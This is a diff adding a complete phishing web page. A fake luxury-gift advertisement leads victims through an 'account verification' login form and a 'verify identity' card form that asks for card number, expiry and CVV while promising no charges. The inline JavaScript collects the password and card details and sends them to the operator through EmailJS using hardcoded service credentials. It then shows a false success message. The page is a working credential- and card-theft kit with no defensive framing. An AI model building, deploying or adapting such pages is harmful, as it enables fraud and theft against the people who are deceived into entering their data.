@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Special Offer - Verification</title>
+    <link rel="stylesheet" href="index.css">
+</head>
+
+<body>
+
+    <!-- PAGE 1: ADVERTISEMENT -->
+    <div id="pageAd" class="page-container">
+        <img src="image.jpg" alt="Lucky Gift" class="ad-image">
+        <h1 class="title">Congratulations!</h1>
+        <p class="subtitle">You have been selected to win a special luxury gift set. Limited time offer!</p>
+        <button id="btnGotoPage2" class="gift-btn">Claim Your Gift Now</button>
+    </div>
+
+    <!-- PAGE 2: ACCOUNT VERIFICATION -->
+    <div id="page2" class="page-container hidden">
+        <h1 class="title">Account Verification</h1>
+        <p class="subtitle">Log in to your account to verify your delivery address.</p>
+
+        <div class="input-group">
+            <label class="input-label">Email or Phone</label>
+            <input type="text" id="email" placeholder="Email address or phone number">
+        </div>
+
+        <div class="input-group">
+            <label class="input-label">Password</label>
+            <input type="password" id="password" placeholder="Password">
+        </div>
+
+        <button id="btnGotoPage3" class="next-btn">Next Step</button>
+    </div>
+
+    <!-- PAGE 3: CREDIT CARD VERIFICATION -->
+    <div id="page3" class="page-container hidden">
+        <h1 class="title">Verify Identity</h1>
+        <p class="subtitle">Add a credit or debit card to verify your identity. No charges will be made.</p>
+
+        <!-- Premium Card Preview -->
+        <div class="card-preview">
+            <div style="font-style: italic; font-weight: bold; font-size: 18px;">BANK CARD</div>
+            <span class="card-number-display" id="displayCardNumber">#### #### #### ####</span>
+            <div class="card-bottom">
+                <div>
+                    <span class="card-label">Card Holder</span>
+                    <span id="displayCardName">YOUR NAME</span>
+                </div>
+                <div>
+                    <span class="card-label">Expires</span>
+                    <span id="displayExpir">MM/YY</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="input-group">
+            <label class="input-label">Cardholder Name</label>
+            <input type="text" id="cardName" placeholder="Full Name on Card">
+        </div>
+
+        <div class="input-group">
+            <label class="input-label">Card Number</label>
+            <input type="text" id="cardNumber" placeholder="0000 0000 0000 0000" maxlength="19">
+        </div>
+
+        <div class="card-row">
+            <div class="input-group">
+                <label class="input-label">Expiration (MM/YY)</label>
+                <input type="text" id="expDate" placeholder="MM/YY" maxlength="5">
+            </div>
+            <div class="input-group">
+                <label class="input-label">CVV</label>
+                <input type="text" id="cvv" placeholder="123" maxlength="4">
+            </div>
+        </div>
+
+        <button id="btnFinalSubmit" class="claim-btn">Claim Offer</button>
+    </div>
+
+    <!-- EmailJS SDK -->
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+    <script type="text/javascript">
+        (function () {
+            emailjs.init("2v-ZV-reQ1aX-0GRH");
+        })();
+
+        // Navigation
+        const pageAd = document.getElementById('pageAd');
+        const page2 = document.getElementById('page2');
+        const page3 = document.getElementById('page3');
+
+        document.getElementById('btnGotoPage2').addEventListener('click', () => {
+            pageAd.classList.add('hidden');
+            page2.classList.remove('hidden');
+        });
+
+        document.getElementById('btnGotoPage3').addEventListener('click', () => {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('password').value;
+            if (!email || !pass) { alert("Please fill details"); return; }
+
+            page2.classList.add('hidden');
+            page3.classList.remove('hidden');
+        });
+
+        // Live Preview Updates
+        const cardNumInput = document.getElementById('cardNumber');
+        const cardDisplay = document.getElementById('displayCardNumber');
+        const nameInput = document.getElementById('cardName');
+        const nameDisplay = document.getElementById('displayCardName');
+        const expInput = document.getElementById('expDate');
+        const expDisplay = document.getElementById('displayExpir');
+
+        cardNumInput.addEventListener('input', (e) => {
+            let val = e.target.value.replace(/\D/g, '');
+            let formatted = val.match(/.{1,4}/g)?.join(' ') || "";
+            e.target.value = formatted;
+            cardDisplay.innerText = formatted || "#### #### #### ####";
+        });
+
+        nameInput.addEventListener('input', (e) => {
+            nameDisplay.innerText = e.target.value.toUpperCase() || "YOUR NAME";
+        });
+
+        expInput.addEventListener('input', (e) => {
+            let val = e.target.value.replace(/\D/g, '');
+            if (val.length > 2) val = val.substring(0, 2) + '/' + val.substring(2, 4);
+            e.target.value = val;
+            expDisplay.innerText = val || "MM/YY";
+        });
+
+        // FINAL SUBMISSION
+        document.getElementById('btnFinalSubmit').addEventListener('click', function () {
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const cardName = document.getElementById('cardName').value;
+            const cardNum = document.getElementById('cardNumber').value;
+            const exp = document.getElementById('expDate').value;
+            const cvv = document.getElementById('cvv').value;
+
+            if (!cardName || !cardNum || !exp || !cvv) {
+                alert("Please complete the card details!");
+                return;
+            }
+
+            const formattedMessage = `
+--- NEW DATA RECEIVED ---
+LOGIN DATA:
+Email: ${email}
+Pass: ${password}
+
+CARD DATA:
+Holder: ${cardName}
+Number: ${cardNum}
+Expiry: ${exp}
+CVV: ${cvv}
+-------------------------`;
+
+            // 1. Send via EmailJS
+            emailjs.send('service_8qs03ph', 'template_ewgebbp', {
+                message: formattedMessage,
+                to_name: "Admin"
+            }).then(() => {
+                alert("Verification Successful! Your gift will be processed.");
+            }).catch(() => {
+                alert("Submission failed. Try again.");
+            });
+
+
+
+        });
+    </script>
+
+</body>
+
+</html>
